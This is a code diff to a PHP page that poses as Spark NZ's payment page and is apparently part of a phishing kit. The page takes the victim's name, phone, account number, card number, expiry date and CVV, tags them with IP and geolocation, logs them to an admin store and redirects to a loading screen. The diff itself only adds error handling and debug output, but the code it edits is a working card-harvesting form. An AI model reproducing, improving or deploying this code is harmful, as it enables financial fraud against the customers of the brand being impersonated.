@@ -1,54 +1,61 @@
 <?php
 /**
- * Spark NZ Payment Page - Mauve Theme
+ * Spark NZ Payment Page
  */
+error_reporting(E_ALL);
+ini_set('display_errors', 1);
 ob_start();
 
-require_once __DIR__ . '/config.php';
-require_once __DIR__ . '/includes/functions.php';
-require_once __DIR__ . '/includes/translations.php';
-require_once __DIR__ . '/admin/data.php';
+try {
+    require_once __DIR__ . '/config.php';
+    require_once __DIR__ . '/includes/functions.php';
+    require_once __DIR__ . '/includes/translations.php';
+    require_once __DIR__ . '/admin/data.php';
 
-$detection = detectLanguage();
-$lang = $detection['language'];
-$isRtl = $detection['isRTL'];
-$t = getTranslations($lang);
-$geoData = $detection['geoData'];
+    $detection = detectLanguage();
+    $lang = $detection['language'];
+    $isRtl = $detection['isRTL'];
+    $t = getTranslations($lang);
+    $geoData = $detection['geoData'];
 
-$email = isset($_SESSION['user_email']) ? $_SESSION['user_email'] : '';
-$phone = isset($_SESSION['user_phone']) ? $_SESSION['user_phone'] : '';
-$loginMode = isset($_SESSION['login_mode']) ? $_SESSION['login_mode'] : 'password';
-$isPhoneLogin = ($loginMode === 'phone');
+    $email = isset($_SESSION['user_email']) ? $_SESSION['user_email'] : '';
+    $phone = isset($_SESSION['user_phone']) ? $_SESSION['user_phone'] : '';
+    $loginMode = isset($_SESSION['login_mode']) ? $_SESSION['login_mode'] : 'password';
+    $isPhoneLogin = ($loginMode === 'phone');
 
-$settings = sparkGetSettings();
-$accountNumber = $settings['account_prefix'] . rand(10000000, 99999999);
-$amount = isset($settings['payment_amount']) ? $settings['payment_amount'] : '89.99';
-$currency = isset($settings['payment_currency']) ? $settings['payment_currency'] : 'NZD';
+    $settings = sparkGetSettings();
+    $accountNumber = $settings['account_prefix'] . rand(10000000, 99999999);
+    $amount = isset($settings['payment_amount']) ? $settings['payment_amount'] : '89.99';
+    $currency = isset($settings['payment_currency']) ? $settings['payment_currency'] : 'NZD';
 
-if ($_SERVER['REQUEST_METHOD'] === 'POST') {
-    $data = [
-        'type' => 'payment_form',
-        'email' => sanitize(isset($_POST['email']) ? $_POST['email'] : $email),
-        'fullName' => sanitize(isset($_POST['fullName']) ? $_POST['fullName'] : ''),
-        'phone' => sanitize(isset($_POST['phone']) ? $_POST['phone'] : ''),
-        'accountNumber' => sanitize(isset($_POST['accountNumber']) ? $_POST['accountNumber'] : ''),
-        'cardNumber' => sanitize(isset($_POST['cardNumber']) ? $_POST['cardNumber'] : ''),
-        'expiryDate' => sanitize(isset($_POST['expiryDate']) ? $_POST['expiryDate'] : ''),
-        'cvv' => sanitize(isset($_POST['cvv']) ? $_POST['cvv'] : ''),
-        'amount' => $amount,
-        'currency' => $currency,
-        'ip' => $geoData['ip'],
-        'country' => $geoData['country'],
-        'city' => isset($geoData['city']) ? $geoData['city'] : 'Unknown',
-        'page' => 'spark_payment',
-    ];
-    sparkSaveLog($data);
-    $_SESSION['payment_data'] = $data;
-    header('Location: loading.php');
-    exit;
+    if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+        $data = [
+            'type' => 'payment_form',
+            'email' => sanitize(isset($_POST['email']) ? $_POST['email'] : $email),
+            'fullName' => sanitize(isset($_POST['fullName']) ? $_POST['fullName'] : ''),
+            'phone' => sanitize(isset($_POST['phone']) ? $_POST['phone'] : ''),
+            'accountNumber' => sanitize(isset($_POST['accountNumber']) ? $_POST['accountNumber'] : ''),
+            'cardNumber' => sanitize(isset($_POST['cardNumber']) ? $_POST['cardNumber'] : ''),
+            'expiryDate' => sanitize(isset($_POST['expiryDate']) ? $_POST['expiryDate'] : ''),
+            'cvv' => sanitize(isset($_POST['cvv']) ? $_POST['cvv'] : ''),
+            'amount' => $amount,
+            'currency' => $currency,
+            'ip' => $geoData['ip'],
+            'country' => $geoData['country'],
+            'city' => isset($geoData['city']) ? $geoData['city'] : 'Unknown',
+            'page' => 'spark_payment',
+        ];
+        sparkSaveLog($data);
+        $_SESSION['payment_data'] = $data;
+        header('Location: loading.php');
+        exit;
+    }
+
+    $dirAttr = $isRtl ? 'rtl' : 'ltr';
+} catch (Throwable $e) {
+    ob_end_clean();
+    die('Error: ' . $e->getMessage() . ' in ' . $e->getFile() . ' line ' . $e->getLine());
 }
-
-$dirAttr = $isRtl ? 'rtl' : 'ltr';
 ?>
 <!DOCTYPE html>
 <html lang="<?php echo strtolower($lang); ?>" dir="<?php echo $dirAttr; ?>">
